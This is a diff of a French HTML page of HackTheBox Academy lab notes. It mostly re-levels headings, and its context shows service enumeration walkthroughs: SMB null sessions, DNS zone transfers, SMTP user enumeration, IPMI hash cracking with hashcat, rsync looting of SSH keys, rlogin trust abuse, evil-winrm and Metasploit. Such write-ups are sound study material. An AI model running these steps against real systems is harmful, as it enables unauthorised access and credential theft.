 <p>Scan rapide du port FTP (adapté à <em>ton</em> IP cible) :</p>
 <div class="codehilite">
 <pre><span></span><code>nmap<span class="w"> </span>-sV<span class="w"> </span>-sC<span class="w"> </span>-p21<span class="w"> </span>&lt;IP_cible&gt;
@@ -3433,7 +3439,7 @@ telnet<span class="w"> </span>&lt;IP_cible&gt;<span class="w"> </span><span clas
 <div class="codehilite"><pre><code>220 "Welcome to the HTB Academy vsFTP service."
 
 </code></pre></div>
-<h3>Se connecter &amp; trouver <code>flag.txt</code></h3>
+<h4>Se connecter &amp; trouver <code>flag.txt</code></h4>
 <p>Test du login anonyme :</p>
 <div class="codehilite">
 <pre><span></span><code>ftp<span class="w"> </span>&lt;IP_cible&gt;
@@ -3460,8 +3466,8 @@ ftp&gt; exit
 <pre><span></span><code>cat<span class="w"> </span>flag.txt
 </code></pre>
 </div>
-<h2>SMB – version, partage, domaine, infos &amp; flag</h2>
-<h3>Version du serveur SMB (bannière complète)</h3>
+<h3>SMB – version, partage, domaine, infos &amp; flag</h3>
+<h4>Version du serveur SMB (bannière complète)</h4>
 <p>Scan :</p>
 <div class="codehilite">
 <pre><span></span><code>nmap<span class="w"> </span>-sV<span class="w"> </span>-sC<span class="w"> </span>-p139,445<span class="w"> </span>&lt;IP_cible&gt;
@@ -3472,7 +3478,7 @@ ftp&gt; exit
 445/tcp open  netbios-ssn Samba smbd 4.6.2
 
 </code></pre></div>
-<h3>Nom du partage accessible + <code>flag.txt</code></h3>
+<h4>Nom du partage accessible + <code>flag.txt</code></h4>
 <p>Lister les partages avec <code>smbclient</code> (null session) :</p>
 <div class="codehilite">
 <pre><span></span><code>smbclient<span class="w"> </span>-N<span class="w"> </span>-L<span class="w"> </span>//&lt;IP_cible&gt;
@@ -3503,8 +3509,8 @@ smb: \&gt; exit
 <pre><span></span><code>cat<span class="w"> </span>flag.txt
 </code></pre>
 </div>
-<h3>Domaine, infos de partage, chemin système</h3>
-<h3>Domaine &amp; infos du serveur</h3>
+<h4>Domaine, infos de partage, chemin système</h4>
+<h4>Domaine &amp; infos du serveur</h4>
 <p><code>rpcclient</code> en null session :</p>
 <div class="codehilite">
 <pre><span></span><code>rpcclient<span class="w"> </span>-U<span class="w"> </span><span class="s2">""</span><span class="w"> </span>&lt;IP_cible&gt;
@@ -3522,7 +3528,7 @@ Server:         DEVSMB
 
 </code></pre></div>
 <p>Le <strong>nom de domaine</strong> demandé = ce champ <code>Domain:</code>.</p>
-<h3>Infos détaillées sur un partage spécifique</h3>
+<h4>Infos détaillées sur un partage spécifique</h4>
 <p>Toujours dans <code>rpcclient</code> :</p>
 <div class="codehilite"><pre><code>rpcclient $&gt; netshareenumall
 rpcclient $&gt; netsharegetinfo &lt;sharename&gt;
@@ -3548,8 +3554,8 @@ rpcclient $&gt; netsharegetinfo &lt;sharename&gt;
 <li>Détails du partage = ce que <code>netsharegetinfo</code> t’affiche.</li>
 <li>Chemin système = ce <code>path</code>, adapté au format demandé.</li>
 </ul>
-<h2>NFS – trouver les flags dans <code>nfs</code> &amp; <code>nfsshare</code></h2>
-<h3>Énumérer NFS</h3>
+<h3>NFS – trouver les flags dans <code>nfs</code> &amp; <code>nfsshare</code></h3>
+<h4>Énumérer NFS</h4>
 <p>Nmap :</p>
 <div class="codehilite">
 <pre><span></span><code>nmap<span class="w"> </span>-sV<span class="w"> </span>-sC<span class="w"> </span>-p111,2049<span class="w"> </span>&lt;IP_cible&gt;
@@ -3565,7 +3571,7 @@ rpcclient $&gt; netsharegetinfo &lt;sharename&gt;
 /mnt/nfsshare 10.129.14.0/24
 
 </code></pre></div>
-<h3>Monter les partages &amp; lire <code>flag.txt</code></h3>
+<h4>Monter les partages &amp; lire <code>flag.txt</code></h4>
 <p>Crée un dossier de montage :</p>
 <div class="codehilite">
 <pre><span></span><code>mkdir<span class="w"> </span>nfs
@@ -3595,9 +3601,9 @@ cat<span class="w"> </span>flag.txt
 sudo<span class="w"> </span>umount<span class="w"> </span>./nfs<span class="w"> </span>./nfsshare
 </code></pre>
 </div>
-<h2>DNS – FQDN, zone transfer, IP de DC1, host x.x.x.203</h2>
+<h3>DNS – FQDN, zone transfer, IP de DC1, host x.x.x.203</h3>
 <p>On suppose que la machine cible est un DNS pour <code>inlanefreight.htb</code>.</p>
-<h3>FQDN de la cible pour le domaine</h3>
+<h4>FQDN de la cible pour le domaine</h4>
 <p>Si tu connais l’IP du DNS (ex: <code>&lt;IP_DNS&gt;</code>):</p>
 <div class="codehilite">
 <pre><span></span><code>dig<span class="w"> </span>-x<span class="w"> </span>&lt;IP_DNS&gt;<span class="w"> </span>@&lt;IP_DNS&gt;
@@ -3609,7 +3615,7 @@ sudo<span class="w"> </span>umount<span class="w"> </span>./nfs<span class="w"> 
 </code></pre>
 </div>
 <p>Tu cherches le <strong>nom complet</strong> (FQDN) associé à l’IP de la cible, ex. <code>ns.inlanefreight.htb</code>.</p>
-<h3>Zone transfer &amp; TXT (HTB{...})</h3>
+<h4>Zone transfer &amp; TXT (HTB{...})</h4>
 <p>Test AXFR sur le domaine principal :</p>
 <div class="codehilite">
 <pre><span></span><code>dig<span class="w"> </span>axfr<span class="w"> </span>inlanefreight.htb<span class="w"> </span>@&lt;IP_DNS&gt;
@@ -3623,7 +3629,7 @@ sudo<span class="w"> </span>umount<span class="w"> </span>./nfs<span class="w"> 
 <li>TXT (avec un <code>HTB{...}</code>)</li>
 </ul>
 <p>👉 Tu soumets <strong>exactement</strong> le TXT de type <code>HTB{...}</code>.</p>
-<h3>IP de <code>DC1</code></h3>
+<h4>IP de <code>DC1</code></h4>
 <p>Si la zone transfer marche déjà, tu la verras dans la sortie précédente. Sinon :</p>
 <div class="codehilite">
 <pre><span></span><code>dig<span class="w"> </span>dc1.inlanefreight.htb<span class="w"> </span>@&lt;IP_DNS&gt;
@@ -3634,7 +3640,7 @@ sudo<span class="w"> </span>umount<span class="w"> </span>./nfs<span class="w"> 
 
 </code></pre></div>
 <p>👉 Tu soumets cette IPv4.</p>
-<h3>FQDN dont l’IP finit par <code>.203</code></h3>
+<h4>FQDN dont l’IP finit par <code>.203</code></h4>
 <p>Si tu as fait un AXFR sur une zone interne (par ex.) :</p>
 <div class="codehilite">
 <pre><span></span><code>dig<span class="w"> </span>axfr<span class="w"> </span>internal.inlanefreight.htb<span class="w"> </span>@&lt;IP_DNS&gt;
@@ -3645,8 +3651,8 @@ sudo<span class="w"> </span>umount<span class="w"> </span>./nfs<span class="w"> 
 
 </code></pre></div>
 <p>👉 Tu soumets ce <strong>FQDN complet</strong> (ex: <code>mail1.internal.inlanefreight.htb</code> si c’est le cas chez toi).</p>
-<h2>SMTP – bannière &amp; user existant</h2>
-<h3>Bannière + version</h3>
+<h3>SMTP – bannière &amp; user existant</h3>
+<h4>Bannière + version</h4>
 <p>Scan Nmap :</p>
 <div class="codehilite">
 <pre><span></span><code>nmap<span class="w"> </span>-sV<span class="w"> </span>-sC<span class="w"> </span>-p25<span class="w"> </span>&lt;IP_cible&gt;
@@ -3668,7 +3674,7 @@ telnet<span class="w"> </span>&lt;IP_cible&gt;<span class="w"> </span><span clas
 <div class="codehilite"><pre><code>220 ESMTP Server
 
 </code></pre></div>
-<h3>Enum user avec <code>VRFY</code></h3>
+<h4>Enum user avec <code>VRFY</code></h4>
 <p>Connexion :</p>
 <div class="codehilite">
 <pre><span></span><code>telnet<span class="w"> </span>&lt;IP_cible&gt;<span class="w"> </span><span class="m">25</span>
@@ -3689,8 +3695,8 @@ VRFY cry0l1t3
 <li>Si le serveur est “honnête”, il renverra une réponse différente pour un user existant (ex : <code>252 2.0.0</code> ou <code>250 2.1.5</code>) / ou une erreur pour ceux qui n’existent pas.</li>
 <li>Si tous renvoient la même chose (comme dans l’exemple du cours), la question du lab te guidera souvent vers <strong>un user précis trouvé ailleurs</strong> (par exemple via d’autres services).</li>
 </ul>
-<h2>IMAP / POP3 (Dovecot)</h2>
-<h3>Objectifs des questions</h3>
+<h3>IMAP / POP3 (Dovecot)</h3>
+<h4>Objectifs des questions</h4>
 <ul>
 <li>Organisation (subject du certificat)</li>
 <li>FQDN du serveur mail</li>
@@ -3699,7 +3705,7 @@ VRFY cry0l1t3
 <li>Admin email</li>
 <li>Lire les mails (flag)</li>
 </ul>
-<h3>Méthode</h3>
+<h4>Méthode</h4>
 <p><strong>Scan Nmap des ports mail</strong></p>
 <div class="codehilite">
 <pre><span></span><code>nmap<span class="w"> </span>-sV<span class="w"> </span>-sC<span class="w"> </span>-p110,143,993,995<span class="w"> </span>&lt;IP&gt;
@@ -3751,14 +3757,14 @@ A4 FETCH 1 all
 <li>dans le certificat (<code>emailAddress=...</code>)</li>
 <li>ou dans un mail dans la boîte (signature, From, etc.).</li>
 </ul>
-<h2>SNMP</h2>
-<h3>Objectifs</h3>
+<h3>SNMP</h3>
+<h4>Objectifs</h4>
 <ul>
 <li>Email de l’admin</li>
 <li>Version custom du serveur SNMP</li>
 <li>Sortie d’un script custom (flag)</li>
 </ul>
-<h3>Méthode</h3>
+<h4>Méthode</h4>
 <ol>
 <li><strong>Tester le community string “public”</strong></li>
 </ol>
@@ -3788,13 +3794,13 @@ A4 FETCH 1 all
 <li>un OID qui renvoie une <strong>version custom</strong></li>
 <li>un OID qui renvoie la sortie d’un <strong>script custom</strong> (souvent quelque chose qui ressemble à un message ou directement un <code>HTB{...}</code>).</li>
 </ul>
-<h2>MySQL</h2>
-<h3>Objectifs</h3>
+<h3>MySQL</h3>
+<h4>Objectifs</h4>
 <ul>
 <li>Version du MySQL (<code>MySQL X.X.XX</code>)</li>
 <li>Avec <code>robin:robin</code>, récupérer l’email de <strong>Otto Lang</strong></li>
 </ul>
-<h3>Méthode</h3>
+<h4>Méthode</h4>
 <p><strong>Scan Nmap MySQL</strong></p>
 <div class="codehilite">
 <pre><span></span><code>nmap<span class="w"> </span>-sV<span class="w"> </span>-sC<span class="w"> </span>-p3306<span class="w"> </span>&lt;IP&gt;<span class="w"> </span>--script<span class="w"> </span>mysql*
@@ -3832,13 +3838,13 @@ A4 FETCH 1 all
 </code></pre>
 </div>
 <p>Récupère le champ <code>email</code>.</p>
-<h2>MSSQL</h2>
-<h3>Objectifs</h3>
+<h3>MSSQL</h3>
+<h4>Objectifs</h4>
 <ul>
 <li>Hostname du serveur MSSQL</li>
 <li>Nom de la base non par défaut avec <code>backdoor:Password1</code></li>
 </ul>
-<h3>Méthode</h3>
+<h4>Méthode</h4>
 <p><strong>Scan Nmap MSSQL</strong></p>
 <div class="codehilite">
 <pre><span></span><code>nmap<span class="w"> </span>-sV<span class="w"> </span>-p1433<span class="w"> </span>--script<span class="w"> </span>ms-sql-info,ms-sql-ntlm-info<span class="w"> </span>&lt;IP&gt;
@@ -3862,12 +3868,12 @@ python3<span class="w"> </span>mssqlclient.py<span class="w"> </span>backdoor:Pa
 </code></pre>
 </div>
 <p>Tu ignores les bases système (<code>master</code>, <code>model</code>, <code>msdb</code>, <code>tempdb</code>) et tu relèves le <strong>nom de la base non par défaut</strong>.</p>
-<h2>Oracle TNS</h2>
-<h3>Objectif</h3>
+<h3>Oracle TNS</h3>
+<h4>Objectif</h4>
 <ul>
 <li>Hash du user <code>DBSNMP</code></li>
 </ul>
-<h3>Méthode</h3>
+<h4>Méthode</h4>
 <p><strong>Scan Nmap TNS</strong></p>
 <div class="codehilite">
 <pre><span></span><code>nmap<span class="w"> </span>-sV<span class="w"> </span>-p1521<span class="w"> </span>&lt;IP&gt;<span class="w"> </span>--open
@@ -3898,13 +3904,13 @@ sqlplus<span class="w"> </span>scott/tiger@&lt;IP&gt;/&lt;SID&gt;<span class="w"
 </code></pre>
 </div>
 <p>Tu soumets le hash tel quel (format demandé par l’énoncé).</p>
-<h2>IPMI</h2>
-<h3>Objectifs</h3>
+<h3>IPMI</h3>
+<h4>Objectifs</h4>
 <ul>
 <li>Username IPMI</li>
 <li>Mot de passe en clair</li>
 </ul>
-<h3>Méthode</h3>
+<h4>Méthode</h4>
 <p><strong>Scan Nmap IPMI</strong></p>
 <div class="codehilite">
 <pre><span></span><code>nmap<span class="w"> </span>-sU<span class="w"> </span>--script<span class="w"> </span>ipmi-version<span class="w"> </span>-p623<span class="w"> </span>&lt;IP&gt;
@@ -3930,7 +3936,7 @@ run
 <pre><span></span><code>hashcat<span class="w"> </span>-m<span class="w"> </span><span class="m">7300</span><span class="w"> </span>ipmi_hashes.txt<span class="w"> </span>-a<span class="w"> </span><span class="m">3</span><span class="w"> </span>?1?1?1?1?1?1?1?1<span class="w"> </span>-1<span class="w"> </span>?d?u
 </code></pre>
 </div>
-<h1>Recon global</h1>
+<h2>Recon global</h2>
 <p>Avant de se jeter sur SSH/RDP/WinRM, toujours commencer par un scan :</p>
 <div class="codehilite">
 <pre><span></span><code>nmap<span class="w"> </span>-sC<span class="w"> </span>-sV<span class="w"> </span>-p-<span class="w"> </span>&lt;IP&gt;
@@ -3953,9 +3959,9 @@ run
 </ul></li>
 </ul>
 <p>Ensuite tu affines par service.</p>
-<h1>Linux Remote Management</h1>
-<h2>SSH</h2>
-<h3>a) Footprinting / version</h3>
+<h2>Linux Remote Management</h2>
+<h3>SSH</h3>
+<h4>a) Footprinting / version</h4>
 <p>Scan ciblé :</p>
 <div class="codehilite">
 <pre><span></span><code>nmap<span class="w"> </span>-sV<span class="w"> </span>-p22<span class="w"> </span>&lt;IP&gt;
@@ -3974,7 +3980,7 @@ run
 <li>Version SSH → utile pour chercher d’éventuels CVE</li>
 <li>Algo KEX, host keys, ciphers, etc.</li>
 </ul>
-<h3>Auth methods &amp; brute potentiel</h3>
+<h4>Auth methods &amp; brute potentiel</h4>
 <p>Teste une connexion verbeuse :</p>
 <div class="codehilite">
 <pre><span></span><code>ssh<span class="w"> </span>-v<span class="w"> </span>user@&lt;IP&gt;
@@ -3996,7 +4002,7 @@ run
 </code></pre>
 </div>
 <p><em>(À adapter aux règles du lab / engagement évidemment.)</em></p>
-<h3>c) Points de config “dangereux” (côté théorie / exam)</h3>
+<h4>c) Points de config “dangereux” (côté théorie / exam)</h4>
 <p>Dans <code>/etc/ssh/sshd_config</code>, les options à surveiller :</p>
 <ul>
 <li><code>PermitRootLogin yes</code></li>
@@ -4007,8 +4013,8 @@ run
 <li><code>AllowTcpForwarding yes</code>, <code>PermitTunnel</code> (pivot facile)</li>
 </ul>
 <p>Dans un vrai audit, tu cherches ces options pour du <strong>hardening</strong> ou des vecteurs d’attaque (brute-force, root login direct, etc.).</p>
-<h2>Rsync</h2>
-<h3>Détection</h3>
+<h3>Rsync</h3>
+<h4>Détection</h4>
 <div class="codehilite">
 <pre><span></span><code>nmap<span class="w"> </span>-sV<span class="w"> </span>-p873<span class="w"> </span>&lt;IP&gt;
 </code></pre>
@@ -4017,7 +4023,7 @@ run
 <div class="codehilite"><pre><code>873/tcp open  rsync   (protocol version 31)
 
 </code></pre></div>
-<h3>Voir les modules disponibles</h3>
+<h4>Voir les modules disponibles</h4>
 <p>Connexion brute avec <code>nc</code> :</p>
 <div class="codehilite">
 <pre><span></span><code>nc<span class="w"> </span>-nv<span class="w"> </span>&lt;IP&gt;<span class="w"> </span><span class="m">873</span>
@@ -4032,7 +4038,7 @@ dev             Dev Tools
 
 </code></pre></div>
 <p>Ici, <code>dev</code> est un <strong>module</strong> (un “share rsync”).</p>
-<h3>Lister le contenu d’un module</h3>
+<h4>Lister le contenu d’un module</h4>
 <div class="codehilite">
 <pre><span></span><code>rsync<span class="w"> </span>-av<span class="w"> </span>--list-only<span class="w"> </span>rsync://&lt;IP&gt;/dev
 </code></pre>
@@ -4043,15 +4049,15 @@ dev             Dev Tools
 <li>Répertoires <code>.ssh</code> (clé privée, known_hosts, etc.)</li>
 <li>Scripts, backups, dumps</li>
 </ul>
-<h3>Récupérer les fichiers</h3>
+<h4>Récupérer les fichiers</h4>
 <div class="codehilite">
 <pre><span></span><code>rsync<span class="w"> </span>-av<span class="w"> </span>rsync://&lt;IP&gt;/dev<span class="w"> </span>./loot_rsync
 </code></pre>
 </div>
 <p>Puis tu fouilles localement.</p>
 <p>Souvent, un rsync mal configuré → fuite de clés SSH → accès SSH → escalade.</p>
-<h2>R-Services (rexec, rlogin, rsh)</h2>
-<h3>Détection</h3>
+<h3>R-Services (rexec, rlogin, rsh)</h3>
+<h4>Détection</h4>
 <div class="codehilite">
 <pre><span></span><code>nmap<span class="w"> </span>-sV<span class="w"> </span>-p512,513,514<span class="w"> </span>&lt;IP&gt;
 </code></pre>
@@ -4063,7 +4069,7 @@ dev             Dev Tools
 
 </code></pre></div>
 <p>Ça indique la présence des <strong>r-services</strong>.</p>
-<h3>Comprendre la confiance (hosts.equiv / .rhosts)</h3>
+<h4>Comprendre la confiance (hosts.equiv / .rhosts)</h4>
 <ul>
 <li><code>/etc/hosts.equiv</code> → global (pour tout le système)</li>
 <li><code>~user/.rhosts</code> → par utilisateur</li>
@@ -4081,14 +4087,14 @@ htb-student     10.0.17.5
 
 </code></pre></div>
 <p><code>+</code> = wildcard → host/user de conf <strong>ultra dangereuse</strong> (accès sans mot de passe).</p>
-<h3>Exploiter avec rlogin / rsh</h3>
+<h4>Exploiter avec rlogin / rsh</h4>
 <p>Si ton host/IP est “trusted”, tu peux tenter :</p>
 <div class="codehilite">
 <pre><span></span><code>rlogin<span class="w"> </span>&lt;IP&gt;<span class="w"> </span>-l<span class="w"> </span>htb-student
 </code></pre>
 </div>
 <p>Si ça passe, tu as un shell <strong>sans mot de passe</strong> 👀</p>
-<h3>Enum des utilisateurs loggés</h3>
+<h4>Enum des utilisateurs loggés</h4>
 <p>Une fois sur la machine (ou depuis ton réseau si les services sont actifs) :</p>
 <div class="codehilite">
 <pre><span></span><code>rwho
@@ -4102,9 +4108,9 @@ rusers<span class="w"> </span>-al<span class="w"> </span>&lt;IP&gt;
 <li>TTY, heure de login</li>
 </ul>
 <p>C’est précieux pour de la <strong>lateral movement</strong> et de l’énumération d’AD.</p>
-<h1>Windows Remote Management</h1>
-<h2>RDP (3389)</h2>
-<h3>Footprinting avec Nmap</h3>
+<h2>Windows Remote Management</h2>
+<h3>RDP (3389)</h3>
+<h4>Footprinting avec Nmap</h4>
 <div class="codehilite">
 <pre><span></span><code>nmap<span class="w"> </span>-sV<span class="w"> </span>-sC<span class="w"> </span>-p3389<span class="w"> </span>--script<span class="w"> </span>rdp*<span class="w"> </span>&lt;IP&gt;
 </code></pre>
@@ -4115,7 +4121,7 @@ rusers<span class="w"> </span>-al<span class="w"> </span>&lt;IP&gt;
 <li><code>Product_Version</code> → version Windows (ex: <code>10.0.17763</code>)</li>
 <li>Info de sécurité RDP (NLA/CredSSP activé ou pas)</li>
 </ul>
-<h3>rdp-sec-check (optionnel mais stylé)</h3>
+<h4>rdp-sec-check (optionnel mais stylé)</h4>
 <div class="codehilite">
 <pre><span></span><code>git<span class="w"> </span>clone<span class="w"> </span>https://github.com/CiscoCXSecurity/rdp-sec-check.git
 <span class="nb">cd</span><span class="w"> </span>rdp-sec-check
@@ -4128,7 +4134,7 @@ rusers<span class="w"> </span>-al<span class="w"> </span>&lt;IP&gt;
 <li>si RDP Security (ancien) est activé</li>
 <li>si TLS / CredSSP obligatoire (NLA)</li>
 </ul>
-<h3>Connexion avec xfreerdp</h3>
+<h4>Connexion avec xfreerdp</h4>
 <p>Si tu as des creds :</p>
 <div class="codehilite">
 <pre><span></span><code>xfreerdp<span class="w"> </span>/u:USER<span class="w"> </span>/p:<span class="s2">"PASSWORD"</span><span class="w"> </span>/v:&lt;IP&gt;
@@ -4140,8 +4146,8 @@ rusers<span class="w"> </span>-al<span class="w"> </span>&lt;IP&gt;
 <li>Cert self-signed → classique</li>
 </ul>
 <p>Une fois accepté → bureau à distance = pivot graphique.</p>
-<h2>WinRM (5985 / 5986)</h2>
-<h3>Détection</h3>
+<h3>WinRM (5985 / 5986)</h3>
+<h4>Détection</h4>
 <div class="codehilite">
 <pre><span></span><code>nmap<span class="w"> </span>-sV<span class="w"> </span>-sC<span class="w"> </span>-p5985,5986<span class="w"> </span>&lt;IP&gt;<span class="w"> </span>--disable-arp-ping<span class="w"> </span>-n
 </code></pre>
@@ -4150,7 +4156,7 @@ rusers<span class="w"> </span>-al<span class="w"> </span>&lt;IP&gt;
 <div class="codehilite"><pre><code>5985/tcp open  http    Microsoft HTTPAPI httpd 2.0 (SSDP/UPnP)
 
 </code></pre></div>
-<h3>Connexion avec evil-winrm</h3>
+<h4>Connexion avec evil-winrm</h4>
 <p>Avec des identifiants valides (souvent un user de domaine / local avec droits RDP/WinRM) :</p>
 <div class="codehilite">
 <pre><span></span><code>evil-winrm<span class="w"> </span>-i<span class="w"> </span>&lt;IP&gt;<span class="w"> </span>-u<span class="w"> </span>USER<span class="w"> </span>-p<span class="w"> </span><span class="s1">'Password123!'</span>
@@ -4167,7 +4173,7 @@ rusers<span class="w"> </span>-al<span class="w"> </span>&lt;IP&gt;
 <li>Lancer des scripts PowerShell (recon, privesc, etc.)</li>
 </ul>
 <p>WinRM = <strong>RCE propre</strong> sur Windows.</p>
-<h2>WMI (via Impacket)</h2>
+<h3>WMI (via Impacket)</h3>
 <p>WMI communique via :</p>
 <ul>
 <li><strong>TCP 135</strong> pour init</li>
@@ -4189,7 +4195,7 @@ ILF-SQL-01
 <li>RDP est filtré / WinRM off</li>
 <li>mais SMB + RPC sont accessibles.</li>
 </ul>
-</div></details><details><summary style="font-weight:600;font-size:1.5em;line-height:1.3;margin:0"><strong>Hacking WordPress</strong></summary><div class="indented"><h2>Directory Indexing → Trouver <code>flag.txt</code> (question de la page 6)</h2>
+</div></details><details class="writeup-section" id="section-hacking-wordpress"><summary><strong>Hacking WordPress</strong></summary><div class="indented"><h2>Directory Indexing → Trouver <code>flag.txt</code> (question de la page 6)</h2>
 <blockquote>
 <p>« …Enumérez manuellement la cible pour tous les répertoires dont le contenu peut être listé… localisez un flag nommé flag.txt… »</p>
 </blockquote>
@@ -4712,7 +4718,7 @@ Server username: www-data (33)
 <li>Désactiver <code>xmlrpc.php</code> si non nécessaire</li>
 <li>Désactiver l’indexation de répertoire côté Apache</li>
 </ul>
-</div></details><details><summary style="font-weight:600;font-size:1.5em;line-height:1.3;margin:0"><strong>Using the Metasploit Framework</strong></summary><div class="indented"><p><figure class="image"><a href="image%201.png"><img alt="image.png" src="image%201.png"/></a></figure></p>
+</div></details><details class="writeup-section" id="section-using-the-metasploit-framework"><summary><strong>Using the Metasploit Framework</strong></summary><div class="indented"><figure class="image"><a href="/static/image/cjca/image%201.png"><img alt="Structure d’un engagement : énumération, exploitation et suivi dans Metasploit. Schéma conservé des notes du module." decoding="async" height="5176" loading="lazy" src="/static/image/cjca/image%201.png" width="2760"/></a><figcaption>Structure d’un engagement : énumération, exploitation et suivi dans Metasploit. Schéma conservé des notes du module.</figcaption></figure>
 <h2>Préface &amp; philosophie des outils</h2>
 <p>Le module commence par une réflexion sur l’usage des outils automatisés (comme Metasploit) :</p>
 <ul>
@@ -5561,8 +5567,8 @@ msf6<span class="w"> </span>exploit<span class="o">(</span>multi/handler<span cl
 <li>L’extension Mimikatz a été remplacée par <code>kiwi</code>. Charger Mimikatz revient désormais à charger Kiwi.</li>
 </ul></li>
 </ul>
-</div></details><details><summary style="font-weight:600;font-size:1.5em;line-height:1.3;margin:0"><strong>Intro to Network Traffic Analysis</strong></summary><div class="indented"><h1>Intro to Network Traffic Analysis</h1>
-<h2>Mini Write-Up en Français</h2>
+</div></details><details class="writeup-section" id="section-intro-to-network-traffic-analysis"><summary><strong>Intro to Network Traffic Analysis</strong></summary><div class="indented"><h2>Intro to Network Traffic Analysis</h2>
+<h3>Mini Write-Up en Français</h3>
 <p>L’<strong>analyse de trafic réseau</strong> (Network Traffic Analysis – NTA) consiste à <strong>capturer et examiner</strong> les communications qui circulent sur un réseau afin de :</p>
 <ul>
 <li>Comprendre comment les systèmes échangent des données</li>
@@ -5575,7 +5581,7 @@ msf6<span class="w"> </span>exploit<span class="o">(</span>multi/handler<span cl
 <li>des erreurs réseau ou mauvaises configurations</li>
 <li>des signes d’intrusion ou de malware</li>
 </ul>
-<h2>Pourquoi l’analyse de trafic est importante</h2>
+<h3>Pourquoi l’analyse de trafic est importante</h3>
 <p>Un attaquant doit forcément <strong>communiquer</strong> avec le réseau pour :</p>
 <ul>
 <li>se déplacer latéralement,</li>
@@ -5595,8 +5601,8 @@ msf6<span class="w"> </span>exploit<span class="o">(</span>multi/handler<span cl
 <li>la <strong>forensique</strong> et le <strong>threat hunting</strong></li>
 <li>le respect des <strong>exigences de sécurité</strong> et de conformité</li>
 </ul>
-<h2>Bases nécessaires pour faire de la NTA</h2>
-<h3>Modèles OSI &amp; TCP/IP</h3>
+<h3>Bases nécessaires pour faire de la NTA</h3>
+<h4>Modèles OSI &amp; TCP/IP</h4>
 <ul>
 <li><strong>Modèle OSI</strong> : 7 couches, de <strong>Physique (1)</strong> à <strong>Application (7)</strong></li>
 <li><strong>Modèle TCP/IP</strong> : 4 couches – <strong>Link, Internet, Transport, Application</strong></li>
@@ -5607,7 +5613,7 @@ msf6<span class="w"> </span>exploit<span class="o">(</span>multi/handler<span cl
 </blockquote>
 <p>Dans Wireshark, on voit ces couches dans l’ordre <strong>inverse</strong> de la désencapsulation :</p>
 <p>Ethernet en haut, application en bas.</p>
-<h3>Mécanismes d’adressage</h3>
+<h4>Mécanismes d’adressage</h4>
 <ul>
 <li><strong>Adresse MAC</strong> (couche 2 / liaison)
 <ul>
@@ -5624,8 +5630,8 @@ msf6<span class="w"> </span>exploit<span class="o">(</span>multi/handler<span cl
 <li>Types : <em>unicast, anycast, multicast</em> (pas de broadcast)</li>
 </ul></li>
 </ul>
-<h3>Protocoles de transport : TCP vs UDP</h3>
-<h3>TCP</h3>
+<h4>Protocoles de transport : TCP vs UDP</h4>
+<h4>TCP</h4>
 <ul>
 <li>Orienté connexion, fiable</li>
 <li><strong>Three-way handshake</strong> : <code>SYN → SYN/ACK → ACK</code></li>
@@ -5633,7 +5639,7 @@ msf6<span class="w"> </span>exploit<span class="o">(</span>multi/handler<span cl
 <li>Fin de session propre : <code>FIN, ACK / FIN, ACK / ACK</code></li>
 <li>Utilisé notamment par : <strong>HTTP(S), SSH, FTP, SMB, RDP</strong>, etc.</li>
 </ul>
-<h3>UDP</h3>
+<h4>UDP</h4>
 <ul>
 <li>Sans connexion (fire and forget)</li>
 <li>Pas de handshake, pas de garantie de livraison</li>
@@ -5642,8 +5648,8 @@ msf6<span class="w"> </span>exploit<span class="o">(</span>multi/handler<span cl
 <li><strong>DNS</strong>, streaming, VoIP, jeux en ligne, etc.</li>
 </ul></li>
 </ul>
-<h2>Protocoles applicatifs importants</h2>
-<h3>HTTP / HTTPS</h3>
+<h3>Protocoles applicatifs importants</h3>
+<h4>HTTP / HTTPS</h4>
 <p><strong>HTTP</strong> :</p>
 <ul>
 <li>Protocole en clair, sans état (stateless)</li>
@@ -5665,7 +5671,7 @@ msf6<span class="w"> </span>exploit<span class="o">(</span>multi/handler<span cl
 <li><p>Dans les captures, après le handshake, on voit surtout :</p>
 <p>→ <strong>TLS Application Data</strong> (contenu HTTP chiffré)</p></li>
 </ul>
-<h3>FTP</h3>
+<h4>FTP</h4>
 <ul>
 <li>Protocole de <strong>transfert de fichiers</strong>, non chiffré</li>
 <li>Utilise deux ports TCP :
@@ -5689,7 +5695,7 @@ msf6<span class="w"> </span>exploit<span class="o">(</span>multi/handler<span cl
 <li>récupérer au vol des fichiers à partir d’un PCAP</li>
 <li>voir des identifiants transmis en clair</li>
 </ul>
-<h3>SMB</h3>
+<h4>SMB</h4>
 <ul>
 <li>Protocole de partage de fichiers et d’imprimantes, très répandu en environnement Windows</li>
 <li>Utilise principalement le port <strong>TCP 445</strong></li>
@@ -5706,9 +5712,9 @@ msf6<span class="w"> </span>exploit<span class="o">(</span>multi/handler<span cl
 <li>trafic SMB inhabituel entre postes utilisateurs (host-to-host)</li>
 <li>accès à des partages ou chemins non habituels</li>
 </ul>
-<h2>Processus général d’analyse de trafic</h2>
+<h3>Processus général d’analyse de trafic</h3>
 <p>Le module insiste sur un <strong>workflow d’analyse</strong> en quatre grandes phases :</p>
-<h3>Analyse descriptive – <em>Qu’est-ce qui se passe ?</em></h3>
+<h4>Analyse descriptive – <em>Qu’est-ce qui se passe ?</em></h4>
 <ul>
 <li>Définir l’<strong>incident</strong> :
 <ul>
@@ -5725,7 +5731,7 @@ msf6<span class="w"> </span>exploit<span class="o">(</span>multi/handler<span cl
 <blockquote>
 <p>“Sur le réseau 192.168.100.0/24, vérifier s’il y a des téléchargements de superbad.exe et new-crypto-miner.exe via HTTP ou FTP sur les dernières 48h.”</p>
 </blockquote>
-<h3>Analyse diagnostique – <em>Pourquoi ça se produit ?</em></h3>
+<h4>Analyse diagnostique – <em>Pourquoi ça se produit ?</em></h4>
 <ul>
 <li>Capturer le trafic au bon endroit :
 <ul>
@@ -5740,7 +5746,7 @@ msf6<span class="w"> </span>exploit<span class="o">(</span>multi/handler<span cl
 <li>erreurs et comportements anormaux</li>
 </ul></li>
 </ul>
-<h3>Analyse prédictive – <em>Qu’est-ce que ça implique ?</em></h3>
+<h4>Analyse prédictive – <em>Qu’est-ce que ça implique ?</em></h4>
 <ul>
 <li>Comparer aux comportements habituels (baselines)</li>
 <li>Repérer des patterns :
@@ -5756,7 +5762,7 @@ msf6<span class="w"> </span>exploit<span class="o">(</span>multi/handler<span cl
 <li>identifiants utilisés</li>
 </ul></li>
 </ul>
-<h3>Analyse prescriptive – <em>Que doit-on faire ?</em></h3>
+<h4>Analyse prescriptive – <em>Que doit-on faire ?</em></h4>
 <ul>
 <li>Proposer des actions :
 <ul>
